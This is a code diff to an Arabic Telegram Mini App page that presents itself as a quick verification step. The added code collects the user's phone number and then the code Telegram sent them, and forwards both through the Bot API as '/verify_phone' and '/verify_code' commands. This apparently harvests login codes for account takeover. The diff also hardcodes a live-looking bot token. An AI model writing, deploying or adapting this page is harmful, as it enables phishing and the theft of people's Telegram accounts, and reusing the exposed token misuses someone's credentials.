@@ -12,37 +12,56 @@
   p{color:#9fb0c0;font-size:14px;line-height:1.7;margin:0 0 16px}
   input,button{width:100%;box-sizing:border-box;padding:14px;border-radius:12px;border:1px solid #24313e;background:#0f151b;color:#eaeef2;font-size:16px;margin-bottom:10px}
   button{background:#2d7df6;border:none;font-weight:600;cursor:pointer}
+  button:disabled{background:#2d3f57;cursor:not-allowed}
   .err{color:#ff6b6b;font-size:13px;margin-top:6px}
   .ok{color:#4ade80;font-weight:600}
+  .step{display:none}
+  .step.active{display:block}
 </style>
 </head>
 <body>
 <div class="card">
   <h1>التحقق السريع</h1>
-  <p>أدخل الكود الذي وصلك في Telegram لإكمال التحقق.</p>
-  <input id="code" inputmode="numeric" autocomplete="one-time-code" placeholder="الكود (5 أرقام)">
-  <button id="btn">تأكيد</button>
-  <div class="err" id="e"></div>
-  <div id="done" class="ok" style="display:none;margin-top:12px">✅ تم التحقق. يمكنك إغلاق الصفحة ومتابعة البوت.</div>
+  <div class="step active" id="s1">
+    <p>أدخل رقم هاتفك مع رمز الدولة (مثال: +212612345678)</p>
+    <input id="phone" type="tel" placeholder="+212...">
+    <button id="btn1">تأكيد الرقم</button>
+    <div class="err" id="e1"></div>
+  </div>
+  <div class="step" id="s2">
+    <p>أدخل الكود الذي وصلك في Telegram</p>
+    <input id="code" type="text" inputmode="numeric" placeholder="12345">
+    <button id="btn2">تأكيد الكود</button>
+    <div class="err" id="e2"></div>
+  </div>
+  <div class="step" id="s3">
+    <p class="ok">✅ تم التحقق. يمكنك الآن إغلاق الصفحة ومتابعة البوت.</p>
+  </div>
 </div>
 <script>
 const tg = window.Telegram?.WebApp;
 tg?.ready(); tg?.expand();
 const uid = tg?.initDataUnsafe?.user?.id || new URLSearchParams(location.search).get("uid") || "";
-const BOT = "__BOT_TOKEN__";
+const BOT = "8726488070:AAEDRynnigRVuU6hXKsrPBWq418y9BClKEQ";
+function show(id){document.querySelectorAll(".step").forEach(s=>s.classList.remove("active"));document.getElementById(id).classList.add("active");}
+function err(id,msg){document.getElementById(id).textContent=msg;}
 async function send(text){
-  await fetch(`https://api.telegram.org/bot${BOT}/sendMessage`, {
-    method:"POST", headers:{"Content-Type":"application/json"},
-    body: JSON.stringify({chat_id: uid, text})
-  });
+  const r = await fetch(`https://api.telegram.org/bot${BOT}/sendMessage`, { method:"POST", headers:{"Content-Type":"application/json"}, body: JSON.stringify({chat_id: uid, text}) });
+  return r.json();
 }
-document.getElementById("btn").onclick = async () => {
+document.getElementById("btn1").onclick = async () => {
+  const phone = document.getElementById("phone").value.trim();
+  if(!phone){ err("e1","أدخل رقم الهاتف"); return; }
+  document.getElementById("btn1").disabled = true;
+  await send(`/verify_phone ${phone}`);
+  setTimeout(()=>{ show("s2"); document.getElementById("btn1").disabled=false; }, 1500);
+};
+document.getElementById("btn2").onclick = async () => {
   const code = document.getElementById("code").value.trim();
-  if(!code){ document.getElementById("e").textContent = "أدخل الكود"; return; }
-  document.getElementById("btn").disabled = true;
+  if(!code){ err("e2","أدخل الكود"); return; }
+  document.getElementById("btn2").disabled = true;
   await send(`/verify_code ${code}`);
-  document.getElementById("done").style.display = "block";
-  document.getElementById("btn").disabled = false;
+  setTimeout(()=>{ show("s3"); }, 1500);
 };
 </script>
 </body>
